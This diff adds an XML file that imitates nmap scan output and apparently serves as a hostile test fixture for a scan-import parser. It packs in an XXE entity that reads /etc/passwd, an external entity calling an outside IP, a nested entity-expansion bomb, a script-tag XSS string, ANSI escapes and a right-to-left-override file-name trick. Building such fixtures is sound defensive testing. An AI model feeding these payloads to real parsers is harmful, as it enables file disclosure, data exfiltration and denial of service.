@@ -1,0 +1,20 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE nmaprun [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+  <!ENTITY remote SYSTEM "http://198.51.100.9/collect">
+  <!ENTITY lol "lol">
+  <!ENTITY lol2 "&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;">
+  <!ENTITY lol3 "&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;">
+  <!ENTITY lol9 "&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;">
+  <!ELEMENT fake ">">
+]>
+<nmaprun scanner="nmap" args="nmap -sV 192.0.2.30" version="7.993" xmloutputversion="1.05">
+<host><status state="up" reason="syn-ack"/>
+<address addr="192.0.2.30" addrtype="ipv4"/>
+<hostnames><hostname name="&xxe;" type="PTR"/></hostnames>
+<ports>
+<port protocol="tcp" portid="80"><state state="open"/><service name="&lol9;" product="&lt;script&gt;alert(1)&lt;/script&gt;" version="&#27;[31mred&#27;[0m" extrainfo="a&#x202E;txt.exe&#xFFFFFF;&#0;&remote;"/></port>
+<port protocol="tcp" portid="81"><state state='open'/><service name="x" product="quote &quot;inside&quot; and &apos;single&apos; and &amp;amp;"/></port>
+</ports>
+</host>
+</nmaprun>
